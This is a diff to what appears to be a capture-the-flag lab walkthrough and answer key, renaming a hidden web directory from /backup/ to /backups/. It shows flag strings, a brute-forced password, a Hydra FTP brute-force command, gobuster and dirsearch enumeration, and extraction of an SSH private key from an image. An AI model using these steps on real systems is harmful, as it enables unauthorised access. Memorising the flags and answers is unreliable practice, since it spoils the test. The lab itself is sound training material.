@@ -27,8 +27,8 @@ flowchart TD
     
     subgraph Phase3 ["Phase 3: Directory Fuzzing & Stego Key Extraction"]
         J --> K["gobuster / dirsearch on Web Server"]
-        K --> L["Discover Hidden Directory: /backup/"]
-        L --> M["Download Image: /backup/security_backup.png"]
+        K --> L["Discover Hidden Directory: /backups/"]
+        L --> M["Download Image: /backups/security_backup.png"]
         M --> N["Extract & Decode Base64 OpenSSH Key<br/>strings security_backup.png | base64 -d > id_rsa"]
     end
     
@@ -56,7 +56,7 @@ flowchart TD
 | **Phase 1** | **Flag 1** (Web Recon) | `FLAG{w3b_r3c0n_us3rn4m3_f0und_9482}` | Page source of `http://<TARGET_IP>/about.html` | 15 pts |
 | **Phase 2** | Target Password | `CyberVanguard` | CeWL wordlist brute-forced via Hydra on FTP | 15 pts |
 | **Phase 2** | FTP Instruction Clue | `ssh_instructions.txt` | FTP root (`/home/alicesmith/ssh_instructions.txt`) | 10 pts |
-| **Phase 3** | Hidden Web Directory | `/backup/` | Gobuster / Dirsearch discovery | 10 pts |
+| **Phase 3** | Hidden Web Directory | `/backups/` | Gobuster / Dirsearch discovery | 10 pts |
 | **Phase 3** | Decoded SSH Key | `id_rsa` (2048-bit RSA) | Base64-decoded from `security_backup.png` | 15 pts |
 | **Phase 4** | **Flag 2** (User Shell) | `FLAG{ssh_k3y_auth_p0rt_2222_pwn3d_1834}` | `/home/alicesmith/user.txt` (SSH Port 2222) | 10 pts |
 | **Phase 5** | PrivEsc Misconfiguration | `(ALL) NOPASSWD: /usr/bin/find` | Listed via `sudo -l` | 5 pts |
@@ -234,7 +234,7 @@ gobuster dir -u http://<TARGET_IP>/ -w /usr/share/wordlists/dirb/common.txt
 Gobuster v3.6
 ===============================================================
 /about.html           (Status: 200) [Size: 3120]
-/backup               (Status: 301) [Size: 169] [--> /backup/]
+/backups               (Status: 301) [Size: 169] [--> /backups/]
 /login.html           (Status: 200) [Size: 2840]
 /style.css            (Status: 200) [Size: 4520]
 ===============================================================
@@ -246,17 +246,17 @@ dirsearch -u http://<TARGET_IP>/
 ```
 **Output:**
 ```text
-[12:00:00] 301 -  169B  - /backup  ->  /backup/
-[12:00:00] 200 -  850B  - /backup/
+[12:00:00] 301 -  169B  - /backups  ->  /backups/
+[12:00:00] 200 -  850B  - /backups/
 ```
 
 ---
 
 #### Step 3.2: Download the Recovery Image
-Navigate to `http://<TARGET_IP>/backup/` in your browser, or download directly via `wget`:
+Navigate to `http://<TARGET_IP>/backups/` in your browser, or download directly via `wget`:
 
 ```bash
-wget http://<TARGET_IP>/backup/security_backup.png
+wget http://<TARGET_IP>/backups/security_backup.png
 ```
 
 Verify the downloaded file:
@@ -442,9 +442,9 @@ hydra -l alicesmith -P passwords.txt ftp://<TARGET_IP>
 ftp <TARGET_IP> (User: alicesmith | Pass: CyberVanguard)
 ftp> get ssh_instructions.txt
 
-# 5. Web Directory Fuzzing -> Locate /backup/
+# 5. Web Directory Fuzzing -> Locate /backups/
 gobuster dir -u http://<TARGET_IP>/ -w /usr/share/wordlists/dirb/common.txt
-wget http://<TARGET_IP>/backup/security_backup.png
+wget http://<TARGET_IP>/backups/security_backup.png
 
 # 6. Extract id_rsa from Image
 strings security_backup.png | grep -E '^[A-Za-z0-9+/=]{100,}' | base64 -d > id_rsa
